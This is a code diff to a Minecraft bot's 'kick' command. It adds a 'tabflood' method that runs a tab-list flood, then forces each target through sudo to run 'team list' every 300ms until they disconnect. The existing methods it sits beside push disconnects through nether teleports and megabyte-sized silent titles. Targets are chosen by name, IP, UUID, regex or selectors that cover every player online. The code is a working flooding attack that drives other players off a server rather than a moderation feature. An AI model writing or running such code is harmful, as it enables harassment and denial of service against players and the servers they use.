@@ -134,14 +134,18 @@ function keepTeleporting(ctx, target, key, stillOnline, tpTarget = null) {
     return true;
 }
 
-// Three names, two deliveries. `--method tp` (the default) is the nether
-// teleport; `chat` is the old name for the silent oversized title and `title` is
-// the name that says what it does. The flag is taken out of the line before the
-// target is read, so a regex is still free to contain spaces and a player is
-// still free to be called "big", "chat" or "title".
-const METHODS = ['tp', 'chat', 'title'];
+// Method names. `tp` is the nether teleport; `chat` and `title` are the silent
+// oversized title (chat is the default, as before); `tabflood` runs the tabflood
+// flood and then repeats `sudo <target> team list` every 300ms. The flag is taken
+// out of the line before the target is read, so a regex is still free to contain
+// spaces and a player is still free to be called "big", "chat" or "title".
+const METHODS = ['tp', 'chat', 'title', 'tabflood'];
 const CHAT_METHODS = new Set(['chat', 'title']);
 const DEFAULT_METHOD = 'chat';
+// The sudo team list repeat interval for the tabflood method.
+const TABFLOOD_INTERVAL_MS = 300;
+// A sudo target has to be a name the server can resolve.
+const PLAYER_NAME = /^[A-Za-z0-9_]{1,16}$/;
 
 function parseMethod(args) {
     const rest = [];
@@ -213,13 +217,73 @@ function chatReply(done, tellraw = false) {
         `(~${(first.bytes / 1048576).toFixed(1)} MB), every 5 seconds until they leave: ${names}`;
 }
 
+// The tabflood method: run the tabflood flood first (the same code the
+// `tabflood` command uses), then repeat `sudo <target> team list` every 300ms
+// for each chosen target until they leave or `kick stop` clears every loop.
+// The sudo form is `sudo <player> <command...>`, the same form rainbownick uses.
+async function startTabfloodMethod(ctx, players, rawLabel) {
+    const bot = ctx.bot;
+    const tabflood = require('./tabflood');
+
+    // The flood runs first, with the same default option the tabflood command
+    // uses. Its reply is kept so a refused flood does not start the repeat.
+    let floodReply = null;
+    const floodCtx = {
+        ...ctx,
+        args: ['all'],
+        reply: text => {
+            floodReply = text;
+            return ctx.reply(text);
+        }
+    };
+    await tabflood.execute(floodCtx);
+    if (!/^(Flooding|Created)/.test(String(floodReply || ''))) return;
+
+    const names = [];
+    for (const player of players) {
+        const name = String(player?.name || '').trim();
+        if (PLAYER_NAME.test(name)) names.push(name);
+    }
+    if (!names.length) return ctx.reply(`No player name to sudo for ${rawLabel}.`);
+
+    const loops = bot.kickLoops instanceof Map
+        ? bot.kickLoops
+        : (bot.kickLoops = new Map());
+    const started = [];
+    for (const name of names) {
+        const key = `tabflood:${cleanName(name)}`;
+        const command = `sudo ${name} team list`;
+        const stillOnline = () => bot.online instanceof Map && bot.online.has(cleanName(name));
+        clearInterval(loops.get(key));
+        if (!stillOnline() || !ctx.run(command)) continue;
+        const send = () => {
+            if (!stillOnline()) {
+                clearInterval(loops.get(key));
+                loops.delete(key);
+                return;
+            }
+            ctx.run(command);
+        };
+        const timer = setInterval(send, TABFLOOD_INTERVAL_MS);
+        timer.unref?.();
+        loops.set(key, timer);
+        started.push(`${name} (${command})`);
+    }
+    if (!started.length) return ctx.reply('Core is not ready; nothing was sent.');
+    return ctx.reply(
+        `Kicking ${started.length}: tabflood flood sent, then \`sudo <target> team list\` ` +
+        `every ${TABFLOOD_INTERVAL_MS}ms until they leave: ${started.join(', ')}`
+    );
+}
+
 module.exports = {
     name: 'kick',
     aliases: ['k'],
     description:
         'Disconnect one online player by name, IP, UUID, regex or selector. ' +
-        'Methods: tp, chat, title. `kick stop` ends every kick that is still running',
-    usage: 'kick <player|ip|uuid|re:pattern|/pattern/|@a|@p|@r> [--method tp|chat|title] | kick stop',
+        'Methods: tp, chat (default), title, tabflood (tabflood flood, then `sudo <target> team list` every 300ms). ' +
+        '`kick stop` ends every kick that is still running',
+    usage: 'kick <player|ip|uuid|re:pattern|/pattern/|@a|@p|@r> [--method tp|chat|title|tabflood] | kick stop',
     level: 'trusted',
 
     async execute(ctx) {
@@ -263,6 +327,24 @@ module.exports = {
         const online = bot.online instanceof Map ? [...bot.online.values()] : [];
         const self = cleanName(bot.server?.username);
         const everyone = online.filter(player => player?.name && cleanName(player.name) !== self);
+
+        // `--method tabflood`: flood first, then repeat sudo team list per
+        // target. It works for every target shape, so it is handled before the
+        // selector split and the other method branches stay untouched.
+        if (method === 'tabflood') {
+            let players;
+            if (spec.kind === 'selector') {
+                if (!everyone.length) return ctx.reply(`Nobody online matches ${spec.value}.`);
+                const base = spec.value.slice(0, 2);
+                if (base === '@a') players = everyone;
+                else if (base === '@p') players = [nearestPlayer(bot, everyone)];
+                else players = [everyone[Math.floor(Math.random() * everyone.length)]];
+            } else {
+                players = everyone.filter(player => matches(bot, player, spec));
+                if (!players.length) return ctx.reply(`Nobody online matches ${raw}.`);
+            }
+            return startTabfloodMethod(ctx, players, raw);
+        }
 
         // A selector stays a selector in the command, so the server resolves it
         // on every tick; the list only decides when the repeat starts and stops.
